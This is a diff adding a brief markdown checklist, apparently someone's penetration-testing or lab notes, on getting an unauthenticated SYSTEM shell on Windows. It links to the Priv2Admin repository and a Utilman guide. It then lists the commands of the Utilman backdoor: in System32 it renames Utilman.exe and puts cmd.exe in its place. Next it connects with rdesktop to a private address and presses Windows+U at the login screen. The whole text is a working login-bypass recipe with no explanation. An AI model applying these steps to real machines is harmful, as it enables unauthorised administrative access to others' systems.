@@ -1,0 +1,7 @@
+- [ ] [https://github.com/gtworek/Priv2Admin?source=post_page-----ed0bef92cc02------------------------------------------](https://github.com/gtworek/Priv2Admin?source=post_page-----ed0bef92cc02------------------------------------------)
+- [ ] [https://github.com/lovnishverma/windows/blob/main/Utilman.md](https://github.com/lovnishverma/windows/blob/main/Utilman.md)
+- [ ] `cd C:\Windows\System32`
+- [ ] `ren Utilman.exe Utilman.old`
+- [ ] `ren cmd.exe Utilman.exe`
+- [ ] `rdesktop -u "" -g 1280x720 -a 16 -x l 192.168.219.165`
+- [ ] `Windows + u`
